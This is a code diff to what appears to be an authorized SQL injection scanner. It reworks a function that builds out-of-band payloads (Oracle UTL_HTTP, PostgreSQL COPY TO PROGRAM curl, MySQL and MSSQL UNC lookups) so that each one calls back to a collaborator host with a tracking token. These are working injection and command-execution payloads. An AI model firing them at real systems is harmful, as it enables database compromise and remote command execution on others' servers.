@@ -96,17 +96,29 @@ def union_payloads(marker_a: str, marker_b: str, max_columns: int = 5) -> tuple[
 
 
 # --------------------------------------------------------------- out-of-band (OOB)
-def oob_payloads(url: str, host: str) -> tuple[str, ...]:
+def oob_payloads(base: str, token: str, host: str) -> tuple[str, ...]:
     """Payloads that make the database itself reach out to our collaborator — proof
     of injection with no in-band signal. Vendor-specific; only DBs that can make the
     relevant outbound call (Oracle UTL_HTTP, PostgreSQL COPY…PROGRAM, MySQL/MSSQL UNC
-    on Windows) will fire, and only against infrastructure we control."""
+    on Windows) will fire, and only against infrastructure we control.
+
+    The collaborator URL is ``{base}/{token}`` and attribution is by ``token``. The
+    token is **never** placed next to the base as one contiguous URL: the HTTP
+    payloads append it by SQL concatenation (Oracle ``||``) or shell expansion (the
+    PostgreSQL ``curl``), so a plain URL fetcher that lifted a URL substring out of
+    the parameter would reach ``{base}`` with no token and go unattributed. Only a
+    database that *executes* the expression assembles ``{base}/{token}`` and calls
+    back — which is what keeps a generic server-side fetch (SSRF) from being read as
+    blind SQL injection. The UNC payloads carry no token: the HTTP collaborator cannot
+    see them, and they wait on the DNS-based collaborator (PLAN §5)."""
     return (
-        # Oracle — HTTP fetch.
-        f"' || UTL_HTTP.REQUEST('{url}') || '",
-        f"'; SELECT UTL_HTTP.REQUEST('{url}') FROM dual-- -",
-        # PostgreSQL — shell out to curl (needs privileges).
-        f"'; COPY (SELECT '') TO PROGRAM 'curl {url}'-- -",
+        # Oracle — HTTP fetch; the ` || ` with surrounding spaces breaks any greedy
+        # URL match before the token, so only SQL concatenation reaches {base}/{token}.
+        f"' || UTL_HTTP.REQUEST('{base}/' || '{token}') || '",
+        f"'; SELECT UTL_HTTP.REQUEST('{base}/' || '{token}') FROM dual-- -",
+        # PostgreSQL — shell out to curl; the token is produced by `echo` so it is not
+        # part of any URL literal in the parameter, only assembled when the shell runs.
+        f"'; COPY (SELECT '') TO PROGRAM 'curl {base}/`echo {token}`'-- -",
         # MySQL — UNC path load triggers an outbound lookup for {host} (Windows).
         f"' UNION SELECT LOAD_FILE(CONCAT('\\\\\\\\','{host}','\\\\a'))-- -",
         # MSSQL — UNC directory listing triggers an outbound lookup for {host}.
